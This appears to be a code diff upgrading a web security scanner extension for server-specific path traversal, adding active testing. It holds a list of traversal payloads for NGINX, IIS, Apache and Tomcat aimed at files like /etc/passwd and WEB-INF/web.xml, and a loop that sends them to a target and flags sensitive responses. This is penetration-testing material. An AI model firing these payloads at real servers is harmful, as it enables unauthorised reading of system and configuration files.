@@ -1,11 +1,11 @@
-// NGINX/IIS Traversal — Server-specific path traversal detection
-// Checks for NGINX alias misconfiguration, IIS short names, IIS tilde enumeration,
-// Apache mod_rewrite bypass, Tomcat path parameter bypass patterns.
+// NGINX/IIS Traversal — Server-specific path traversal detection and active testing
+// Passive: Detects server type, generates traversal candidates.
+// Active: Sends server-specific traversal payloads, compares responses.
 
 registerExtenderCallbacks({
     extensionName: "NGINX/IIS Traversal",
-    extensionDescription: "Detects server-specific path traversal patterns: NGINX alias, IIS short names, Tomcat path params, Apache rewrite bypass",
-    extensionVersion: "1.0.0",
+    extensionDescription: "Detects server-specific path traversal patterns and actively tests NGINX alias, IIS tilde, Tomcat path params",
+    extensionVersion: "2.0.0",
     extensionAuthor: "Pry"
 });
 
@@ -47,13 +47,66 @@ function detectServerType(resp) {
     if (server.indexOf("apache") !== -1) return "apache";
     if (server.indexOf("tomcat") !== -1) return "tomcat";
 
-    // Check for IIS-specific headers
     if (getHeader(resp.headers, "X-Powered-By")) {
         var xpb = getHeader(resp.headers, "X-Powered-By").toLowerCase();
         if (xpb.indexOf("asp.net") !== -1) return "iis";
     }
 
     return "unknown";
+}
+
+function detectServerFromHeaders(headers) {
+    if (!headers) return "unknown";
+    var server = getHeader(headers, "Server") || "";
+    server = server.toLowerCase();
+    if (server.indexOf("nginx") !== -1) return "nginx";
+    if (server.indexOf("iis") !== -1 || server.indexOf("microsoft") !== -1) return "iis";
+    if (server.indexOf("apache") !== -1) return "apache";
+    if (server.indexOf("tomcat") !== -1) return "tomcat";
+    return "unknown";
+}
+
+function getTraversalPayloads(serverType, path) {
+    var payloads = [];
+    var dirPath = path.substring(0, path.lastIndexOf("/") + 1);
+    if (!dirPath) dirPath = "/";
+
+    if (serverType === "nginx" || serverType === "unknown") {
+        payloads.push({ name: "NGINX alias traversal (../)", path: dirPath + "../" });
+        payloads.push({ name: "NGINX alias traversal (..%2f)", path: dirPath + "..%2f" });
+        payloads.push({ name: "NGINX merge_slashes bypass", path: dirPath + "..//etc/passwd" });
+        payloads.push({ name: "NGINX off-by-slash", path: dirPath.replace(/\/$/, "") + "../" });
+    }
+
+    if (serverType === "iis" || serverType === "unknown") {
+        payloads.push({ name: "IIS backslash traversal", path: dirPath + "..\\" });
+        payloads.push({ name: "IIS encoded backslash", path: dirPath + "..%5c" });
+        payloads.push({ name: "IIS tilde enum", path: dirPath + "~1" });
+        payloads.push({ name: "IIS short name wildcard", path: dirPath + "*~1*" });
+        payloads.push({ name: "IIS double-dot semicolon", path: dirPath + "..;/" });
+        payloads.push({ name: "IIS UNC path", path: dirPath + "..%255c..%255c" });
+    }
+
+    if (serverType === "apache" || serverType === "unknown") {
+        payloads.push({ name: "Apache newline bypass", path: dirPath + "%0a" });
+        payloads.push({ name: "Apache extension append", path: path.replace(/\/$/, "") + ".php/" });
+        payloads.push({ name: "Apache mod_rewrite bypass", path: dirPath + "%2e%2e/%2e%2e/etc/passwd" });
+    }
+
+    if (serverType === "tomcat" || serverType === "unknown") {
+        payloads.push({ name: "Tomcat ..;/ traversal", path: dirPath + "..;/" });
+        payloads.push({ name: "Tomcat path param", path: dirPath + ";foo=bar/../" + path });
+        payloads.push({ name: "Tomcat jsessionid", path: dirPath + ";jsessionid=test/../" });
+        payloads.push({ name: "Tomcat WEB-INF", path: dirPath + "..;/WEB-INF/web.xml" });
+    }
+
+    // Universal
+    payloads.push({ name: "Dot-segment bypass", path: path.replace(/\/$/, "") + "/.//" });
+    payloads.push({ name: "Double URL-encoding", path: dirPath + "..%252f..%252fetc/passwd" });
+    payloads.push({ name: "UTF-8 overlong", path: dirPath + "..%c0%af..%c0%afetc/passwd" });
+    payloads.push({ name: "Null byte truncation", path: dirPath + "..%00/" });
+
+    return payloads;
 }
 
 callbacks.addScannerCheck({
@@ -67,7 +120,6 @@ callbacks.addScannerCheck({
         var baseUrl = getBaseUrl(url);
         var serverType = detectServerType(resp);
 
-        // Skip static assets
         if (/\.(css|js|png|jpg|jpeg|gif|svg|ico|woff|woff2|ttf|eot|map)$/i.test(path)) return [];
 
         var pathKey = host + ":" + path;
@@ -75,110 +127,12 @@ callbacks.addScannerCheck({
         seenPaths[pathKey] = true;
 
         var issues = [];
-        var traversalCandidates = [];
+        var payloads = getTraversalPayloads(serverType, path);
 
-        // NGINX alias traversal — if path has trailing content after a directory
-        if (serverType === "nginx" || serverType === "unknown") {
-            var pathParts = path.split("/");
-            for (var i = 1; i < pathParts.length; i++) {
-                if (pathParts[i] && pathParts[i].length > 0) {
-                    var dirPath = pathParts.slice(0, i + 1).join("/");
-                    // NGINX alias misconfiguration: /dir../
-                    traversalCandidates.push({
-                        technique: "NGINX Alias Traversal",
-                        path: dirPath + "../",
-                        description: "NGINX alias misconfiguration allows directory escape when location block lacks trailing slash"
-                    });
-                    traversalCandidates.push({
-                        technique: "NGINX Alias Traversal",
-                        path: dirPath + "..%2f",
-                        description: "URL-encoded variant of NGINX alias traversal"
-                    });
-                    break;
-                }
-            }
-        }
-
-        // IIS short name / tilde enumeration
-        if (serverType === "iis" || serverType === "unknown") {
-            var dirBase = path.substring(0, path.lastIndexOf("/") + 1);
-            traversalCandidates.push({
-                technique: "IIS Tilde Enumeration",
-                path: dirBase + "~1",
-                description: "IIS 8.3 short filename enumeration — check for 404 vs other responses to enumerate files"
-            });
-            traversalCandidates.push({
-                technique: "IIS Short Name",
-                path: dirBase + "*~1*",
-                description: "IIS short name wildcard — may reveal hidden files via 8.3 naming convention"
-            });
-            traversalCandidates.push({
-                technique: "IIS Path Traversal",
-                path: path + "..\\",
-                description: "Backslash traversal specific to IIS/Windows path handling"
-            });
-            traversalCandidates.push({
-                technique: "IIS Path Traversal",
-                path: path + "..%5c",
-                description: "URL-encoded backslash traversal for IIS"
-            });
-        }
-
-        // Apache mod_rewrite bypass
-        if (serverType === "apache" || serverType === "unknown") {
-            traversalCandidates.push({
-                technique: "Apache mod_rewrite Bypass",
-                path: path + "%0a",
-                description: "Newline injection to bypass mod_rewrite rules"
-            });
-            traversalCandidates.push({
-                technique: "Apache mod_rewrite Bypass",
-                path: path.replace(/\/$/, "") + ".php/",
-                description: "Extension appending to bypass rewrite rules that filter by extension"
-            });
-        }
-
-        // Tomcat path parameter bypass
-        if (serverType === "tomcat" || serverType === "unknown") {
-            traversalCandidates.push({
-                technique: "Tomcat Path Parameter",
-                path: path.replace(/\/$/, "") + ";foo=bar/../" + path,
-                description: "Tomcat path parameter (;) bypass — Tomcat processes path parameters before routing"
-            });
-            traversalCandidates.push({
-                technique: "Tomcat Path Parameter",
-                path: path + "..;/",
-                description: "Tomcat ..;/ traversal — semicolon acts as path parameter delimiter"
-            });
-            traversalCandidates.push({
-                technique: "Tomcat Path Parameter",
-                path: path + ";jsessionid=test/../",
-                description: "Tomcat JSESSIONID path parameter used for traversal"
-            });
-        }
-
-        // Universal traversal candidates
-        traversalCandidates.push({
-            technique: "Dot-Segment Bypass",
-            path: path.replace(/\/$/, "") + "/./",
-            description: "Dot-segment path normalization bypass"
-        });
-        traversalCandidates.push({
-            technique: "Double-URL Encoding",
-            path: path + "..%252f",
-            description: "Double URL-encoded traversal — bypasses single-decode WAF rules"
-        });
-        traversalCandidates.push({
-            technique: "UTF-8 Overlong",
-            path: path + "..%c0%af",
-            description: "UTF-8 overlong encoding of / character for traversal"
-        });
-
-        if (traversalCandidates.length > 0) {
+        if (payloads.length > 0) {
             var candidateList = "";
-            for (var c = 0; c < traversalCandidates.length; c++) {
-                var tc = traversalCandidates[c];
-                candidateList = candidateList + "  [" + tc.technique + "] " + baseUrl + tc.path + "\n    " + tc.description + "\n";
+            for (var c = 0; c < payloads.length; c++) {
+                candidateList += "  [" + payloads[c].name + "] " + baseUrl + payloads[c].path + "\n";
             }
 
             var detectedServer = serverType !== "unknown" ? " (detected: " + serverType + ")" : "";
@@ -188,11 +142,11 @@ callbacks.addScannerCheck({
                 detail: "For " + url + ", the following server-specific path traversal techniques should be tested:\n\n" + candidateList,
                 severity: "medium",
                 confidence: "tentative",
-                remediation: "Test each traversal candidate. If any returns unexpected content, the server may be vulnerable to path traversal. Ensure proper path normalization and input validation.",
+                remediation: "Test each traversal candidate. If any returns unexpected content, the server may be vulnerable to path traversal.",
                 url: url
             });
 
-            callbacks.printOutput("[NGINX/IIS Traversal] Generated " + traversalCandidates.length + " traversal candidates for " + path + detectedServer);
+            callbacks.printOutput("[NGINX/IIS Traversal] Generated " + payloads.length + " traversal candidates for " + path + detectedServer);
         }
 
         // Evict cache
@@ -208,6 +162,122 @@ callbacks.addScannerCheck({
     }
 });
 
-callbacks.addContextMenuItem("Test Nginx / IIS Path Traversal", "scan");
+// ========== ACTIVE CONTEXT MENU HANDLERS ==========
+
+callbacks.addContextMenuItem("Test Path Traversal", "scan");
+callbacks.registerContextMenuHandler("scan", function(targetURL, requestData) {
+    callbacks.printOutput("\n[NGINX/IIS Traversal] === Testing Path Traversal on " + targetURL + " ===");
+
+    var headers = (requestData && requestData.headers) ? requestData.headers : {};
+    var baseUrl = getBaseUrl(targetURL);
+    var path = getPath(targetURL);
+
+    // First, probe to detect server type
+    callbacks.printOutput("[NGINX/IIS Traversal] Sending baseline request to detect server type...");
+    var baseline = helpers.makeHttpRequest("GET", targetURL, headers, "");
+    var serverType = "unknown";
+    var baselineStatus = 0;
+    var baselineLen = 0;
+
+    if (baseline && baseline.status) {
+        baselineStatus = baseline.status;
+        baselineLen = baseline.body ? baseline.body.length : 0;
+        serverType = detectServerFromHeaders(baseline.headers);
+        callbacks.printOutput("[NGINX/IIS Traversal] Baseline: HTTP " + baselineStatus + " (" + baselineLen + " bytes), Server: " + serverType);
+    }
+
+    var payloads = getTraversalPayloads(serverType, path);
+    var findings = 0;
+
+    // Also get a known 404 baseline
+    var notFoundUrl = baseUrl + "/pry-nonexistent-" + Date.now() + "/test";
+    var notFoundResp = helpers.makeHttpRequest("GET", notFoundUrl, headers, "");
+    var notFoundLen = (notFoundResp && notFoundResp.body) ? notFoundResp.body.length : 0;
+    var notFoundStatus = notFoundResp ? notFoundResp.status : 0;
+
+    for (var i = 0; i < payloads.length; i++) {
+        var payload = payloads[i];
+        var testUrl = baseUrl + payload.path;
+        callbacks.printOutput("[NGINX/IIS Traversal] Testing: " + payload.name + " -> " + testUrl);
+
+        var resp = helpers.makeHttpRequest("GET", testUrl, headers, "");
+        if (!resp || !resp.status) {
+            callbacks.printOutput("[NGINX/IIS Traversal]   No response");
+            continue;
+        }
+
+        var respLen = resp.body ? resp.body.length : 0;
+        var isDifferentFromBaseline = resp.status !== baselineStatus || Math.abs(respLen - baselineLen) > 100;
+        var isDifferentFrom404 = resp.status !== notFoundStatus || Math.abs(respLen - notFoundLen) > 100;
+        var hasInterestingContent = resp.body && (
+            resp.body.indexOf("root:") !== -1 ||
+            resp.body.indexOf("[extensions]") !== -1 ||
+            resp.body.indexOf("WEB-INF") !== -1 ||
+            resp.body.indexOf("<?xml") !== -1 ||
+            resp.body.indexOf("Index of") !== -1 ||
+            resp.body.indexOf("Directory listing") !== -1
+        );
+
+        if (hasInterestingContent) {
+            callbacks.printOutput("[NGINX/IIS Traversal] FINDING: Sensitive content returned! HTTP " + resp.status + " (" + respLen + " bytes)");
+            helpers.reportFinding(
+                "Path Traversal: " + payload.name,
+                "high",
+                "The traversal payload '" + payload.name + "' at " + testUrl + " returned sensitive content " +
+                "(HTTP " + resp.status + ", " + respLen + " bytes). The response contains indicators of " +
+                "system files or directory listings.",
+                targetURL
+            );
+            findings++;
+        } else if (resp.status === 200 && isDifferentFromBaseline && isDifferentFrom404 && respLen > 0) {
+            callbacks.printOutput("[NGINX/IIS Traversal] INTERESTING: Different response than baseline. HTTP " + resp.status + " (" + respLen + " bytes)");
+            helpers.reportFinding(
+                "Potential Path Traversal: " + payload.name,
+                "medium",
+                "The traversal payload '" + payload.name + "' at " + testUrl + " returned a different response " +
+                "than the baseline (HTTP " + resp.status + ", " + respLen + " bytes vs baseline " +
+                baselineStatus + ", " + baselineLen + " bytes). Manual review recommended.",
+                targetURL
+            );
+            findings++;
+        } else {
+            callbacks.printOutput("[NGINX/IIS Traversal]   HTTP " + resp.status + " (" + respLen + " bytes) — no traversal indicator");
+        }
+    }
+
+    if (findings === 0) {
+        callbacks.printOutput("[NGINX/IIS Traversal] Result: No path traversal vulnerabilities detected.");
+    } else {
+        callbacks.printOutput("[NGINX/IIS Traversal] Result: " + findings + " potential traversal finding(s).");
+    }
+    callbacks.printOutput("[NGINX/IIS Traversal] === Path traversal test complete ===\n");
+    return null;
+});
+
 callbacks.addContextMenuItem("Generate Server-Specific Payloads", "payloads");
+callbacks.registerContextMenuHandler("payloads", function(targetURL, requestData) {
+    callbacks.printOutput("\n[NGINX/IIS Traversal] === Generating Payloads for " + targetURL + " ===");
+
+    var headers = (requestData && requestData.headers) ? requestData.headers : {};
+    var baseUrl = getBaseUrl(targetURL);
+    var path = getPath(targetURL);
+
+    // Detect server
+    var resp = helpers.makeHttpRequest("GET", targetURL, headers, "");
+    var serverType = "unknown";
+    if (resp && resp.headers) {
+        serverType = detectServerFromHeaders(resp.headers);
+    }
+    callbacks.printOutput("[NGINX/IIS Traversal] Detected server: " + serverType);
+
+    var payloads = getTraversalPayloads(serverType, path);
+
+    callbacks.printOutput("[NGINX/IIS Traversal] Generated " + payloads.length + " payloads for " + serverType + " server:");
+    for (var i = 0; i < payloads.length; i++) {
+        callbacks.printOutput("  " + payloads[i].name + ": " + baseUrl + payloads[i].path);
+    }
+    callbacks.printOutput("[NGINX/IIS Traversal] === Payload generation complete ===\n");
+    return null;
+});
+
 callbacks.printOutput("[NGINX/IIS Traversal] Extension loaded — generating server-specific path traversal candidates");
